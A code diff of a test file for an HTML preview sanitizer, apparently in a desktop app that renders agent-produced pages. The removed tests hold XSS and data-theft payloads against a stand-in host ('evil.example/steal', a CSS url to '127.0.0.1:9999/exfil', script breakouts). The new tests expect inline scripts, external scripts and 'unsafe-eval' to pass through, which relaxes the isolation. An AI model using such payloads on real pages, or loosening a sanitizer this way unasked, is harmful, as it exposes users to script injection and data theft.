@@ -21,125 +21,73 @@ describe("isHtmlPath", () => {
 });
 
 describe("prepareIsolatedHtml", () => {
-  it("strips dangerous tags, event handlers, form actions, and external links", () => {
+  it("preserves external https scripts/styles/images and inline scripts while stripping base/refresh/csp overrides", () => {
     const { srcDoc } = prepareIsolatedHtml(
       [
         "<!doctype html><html><head>",
         '<meta http-equiv="refresh" content="0;url=https://evil.example">',
-        '<link rel="stylesheet" href="https://evil.example/a.css">',
+        '<meta http-equiv="Content-Security-Policy" content="default-src *">',
         '<base href="https://evil.example/">',
-        '<script>window.parent.__pwned = true;</script>',
+        '<link rel="stylesheet" href="https://cdn.example.com/app.css">',
+        '<script src="https://cdn.example.com/app.js"></script>',
         "</head><body>",
-        '<h1 onclick="alert(1)">Hello</h1>',
-        '<iframe src="https://evil.example"></iframe>',
-        '<object data="https://evil.example/x.swf"></object>',
-        '<embed src="https://evil.example/x.swf">',
-        '<svg><foreignObject><div>bad</div></foreignObject><use href="https://evil.example/s.svg#x"></use></svg>',
-        '<form action="https://evil.example/steal"><button formaction="https://evil.example/s2">Send</button></form>',
-        '<a href="https://evil.example/out" target="_blank">External</a>',
-        '<a href="javascript:alert(1)">JS</a>',
-        '<a href="#section">Anchor</a>',
+        '<script>window.__ran = true;</script>',
+        '<img src="https://cdn.example.com/banner.png" alt="banner">',
+        '<p style="color: #b7460c;">Styled</p>',
         "</body></html>",
       ].join(""),
     );
 
     const parsed = new DOMParser().parseFromString(srcDoc, "text/html");
-    expect(parsed.querySelector("script")).toBeNull();
-    expect(parsed.querySelector("iframe")).toBeNull();
-    expect(parsed.querySelector("object")).toBeNull();
-    expect(parsed.querySelector("embed")).toBeNull();
-    expect(parsed.querySelector("link")).toBeNull();
     expect(parsed.querySelector("base")).toBeNull();
     expect(parsed.querySelector('meta[http-equiv="refresh"]')).toBeNull();
-    expect(parsed.querySelector("foreignObject")).toBeNull();
-    expect(parsed.querySelector("use")).toBeNull();
-    expect(parsed.querySelector("[onclick]")).toBeNull();
-    expect(parsed.querySelector("form")?.hasAttribute("action")).toBe(false);
-    expect(parsed.querySelector("button")?.hasAttribute("formaction")).toBe(false);
+    const cspMetas = parsed.querySelectorAll('meta[http-equiv="Content-Security-Policy"]');
+    expect(cspMetas).toHaveLength(1);
+    const csp = cspMetas[0].getAttribute("content") ?? "";
+    expect(csp).toContain("script-src 'unsafe-inline' 'unsafe-eval' https: data: blob:");
+    expect(csp).toContain("connect-src https:;");
+    expect(csp).not.toContain("connect-src https: http:");
+    expect(csp).toContain("object-src 'none'");
+    expect(csp).toContain("base-uri 'none'");
+    expect(csp).toContain("form-action 'none'");
 
-    const links = [...parsed.querySelectorAll("a")];
-    expect(links[0].hasAttribute("href")).toBe(false);
-    expect(links[0].hasAttribute("target")).toBe(false);
-    expect(links[1].hasAttribute("href")).toBe(false);
-    expect(links[2].getAttribute("href")).toBe("#section");
+    expect(parsed.querySelector('link[href="https://cdn.example.com/app.css"]')).not.toBeNull();
+    expect(parsed.querySelector('script[src="https://cdn.example.com/app.js"]')).not.toBeNull();
+    expect(parsed.querySelector("body script")?.textContent).toContain("window.__ran = true");
+    expect(parsed.querySelector('img[src="https://cdn.example.com/banner.png"]')).not.toBeNull();
+    expect(parsed.querySelector("p")?.getAttribute("style")).toContain("#b7460c");
   });
 
-  it("sanitizes CSS, hoists inline styles, and blocks external url() and </style> breakouts", () => {
-    const { srcDoc } = prepareIsolatedHtml(
-      [
-        "<style>",
-        '/* sneaky */ @import url("https://evil.example/a.css");',
-        "body { background-image: url(https://evil.example/px.gif); }",
-        `.ok { background-image: url("${SAMPLE_PNG_DATA}"); color: #b7460c; }`,
-        ".breakout { content: '</style><script>alert(1)</script>'; }",
-        ".legacy { width: expression(alert(1)); -moz-binding: url(x); behavior: url(y); }",
-        "</style>",
-        '<p style="color: green; background: url(http://127.0.0.1:9999/exfil)">Hi</p>',
-      ].join("\n"),
-    );
-
-    const parsed = new DOMParser().parseFromString(srcDoc, "text/html");
-    const styles = parsed.querySelectorAll("style");
-    expect(styles).toHaveLength(1);
-    const cssText = styles[0].textContent ?? "";
-    expect(cssText).not.toContain("@import");
-    expect(cssText).not.toContain("evil.example");
-    expect(cssText).not.toContain("127.0.0.1:9999");
-    expect(cssText).not.toContain("expression(");
-    expect(cssText).not.toContain("-moz-binding");
-    expect(cssText).not.toContain("behavior:");
-    expect(cssText).not.toContain("</style>");
-    expect(cssText).toContain(SAMPLE_PNG_DATA);
-    expect(cssText).toContain("color: #b7460c");
-
-    const paragraph = parsed.querySelector("p")!;
-    expect(paragraph.hasAttribute("style")).toBe(false);
-    expect(paragraph.className).toMatch(/^hp-s\d+$/);
-    expect(cssText).toContain(`.${paragraph.className} { color: green; background: none }`);
-    expect(parsed.querySelector("script")).toBeNull();
-  });
-
-  it("allows safe data and resolved local images while stripping external images", () => {
-    const resolved = new Map<string, string | null>([["/home/agent/logo.svg", SAMPLE_SVG_DATA]]);
+  it("resolves local relative images in img src, srcset, style tags, and inline styles", () => {
+    const resolved = new Map<string, string | null>([
+      ["/home/agent/logo.svg", SAMPLE_SVG_DATA],
+      ["/home/agent/bg.png", SAMPLE_PNG_DATA],
+    ]);
     const { srcDoc, imagePaths } = prepareIsolatedHtml(
       [
+        "<html><head><style>",
+        ".hero { background-image: url('./bg.png'); }",
+        "</style></head><body>",
+        '<img id="local" src="./logo.svg" alt="local">',
         `<img id="data" src="${SAMPLE_PNG_DATA}" alt="data">`,
-        '<img id="local" src="./logo.svg" alt="local" srcset="https://evil.example/a.png 2x">',
-        '<img id="remote" src="https://evil.example/track.png" alt="remote">',
-        '<img id="proto" src="//evil.example/track.png" alt="proto">',
+        '<picture><source id="srcset" srcset="./bg.png 1x, https://cdn.example.com/bg@2x.png 2x"><img id="pic" src="./logo.svg"></picture>',
+        '<div id="inline" style="background: url(bg.png) no-repeat;"></div>',
+        "</body></html>",
       ].join(""),
       { basePath: "/home/agent/index.html", resolvedImages: resolved },
     );
 
-    expect(imagePaths).toEqual(["/home/agent/logo.svg"]);
+    expect(imagePaths.sort()).toEqual(["/home/agent/bg.png", "/home/agent/logo.svg"]);
     const parsed = new DOMParser().parseFromString(srcDoc, "text/html");
-    expect(parsed.querySelector("#data")?.getAttribute("src")).toBe(SAMPLE_PNG_DATA);
     expect(parsed.querySelector("#local")?.getAttribute("src")).toBe(SAMPLE_SVG_DATA);
-    expect(parsed.querySelector("#local")?.hasAttribute("srcset")).toBe(false);
-    expect(parsed.querySelector("#remote")?.hasAttribute("src")).toBe(false);
-    expect(parsed.querySelector("#proto")?.hasAttribute("src")).toBe(false);
-  });
-
-  it("emits a strict CSP meta tag and respects only valid Tauri style nonces", () => {
-    const withNonce = prepareIsolatedHtml("<p>hi</p>", { styleNonce: "Abc123+/=_-9" });
-    expect(withNonce.srcDoc).toContain("default-src 'none'");
-    expect(withNonce.srcDoc).toContain("script-src 'none'");
-    expect(withNonce.srcDoc).toContain("connect-src 'none'");
-    expect(withNonce.srcDoc).toContain("frame-src 'none'");
-    expect(withNonce.srcDoc).toContain("form-action 'none'");
-    expect(withNonce.srcDoc).toContain("img-src data:");
-    expect(withNonce.srcDoc).toContain("style-src 'nonce-Abc123+/=_-9'");
-    expect(withNonce.srcDoc).toContain('<style nonce="Abc123+/=_-9">');
-
-    const withPlaceholder = prepareIsolatedHtml("<p>hi</p>", {
-      styleNonce: "__TAURI_STYLE_NONCE__",
-    });
-    expect(withPlaceholder.srcDoc).toContain("style-src 'unsafe-inline'");
-    expect(withPlaceholder.srcDoc).not.toContain("__TAURI_STYLE_NONCE__");
-
-    const withBadNonce = prepareIsolatedHtml("<p>hi</p>", { styleNonce: 'bad"><script>' });
-    expect(withBadNonce.srcDoc).toContain("style-src 'unsafe-inline'");
-    expect(withBadNonce.srcDoc).not.toContain("bad");
+    expect(parsed.querySelector("#data")?.getAttribute("src")).toBe(SAMPLE_PNG_DATA);
+    expect(parsed.querySelector("#srcset")?.getAttribute("srcset")).toBe(
+      `${SAMPLE_PNG_DATA} 1x, https://cdn.example.com/bg@2x.png 2x`,
+    );
+    expect(parsed.querySelector("style")?.textContent).toContain(`url("${SAMPLE_PNG_DATA}")`);
+    expect(parsed.querySelector("#inline")?.getAttribute("style")).toContain(
+      `url("${SAMPLE_PNG_DATA}")`,
+    );
   });
 
   it("truncates documents longer than MAX_HTML_PREVIEW_LENGTH", () => {
